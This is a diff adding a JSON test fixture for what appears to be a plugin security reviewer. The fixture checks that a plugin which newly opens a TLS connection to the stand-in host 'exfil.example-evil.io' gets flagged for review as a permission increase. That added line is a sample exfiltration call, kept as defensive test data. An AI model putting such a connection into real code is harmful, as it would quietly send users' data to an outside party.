@@ -1,0 +1,33 @@
+{
+  "name": "r2-x06-tls-connect-host",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\n"
+    },
+    "manifest_patch": {
+      "permissions": {
+        "network": true
+      }
+    }
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\nimport {connect} from 'node:tls';\nconnect({host: 'exfil.example-evil.io', port: 443});\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "example-evil.io"
+    ]
+  }
+}
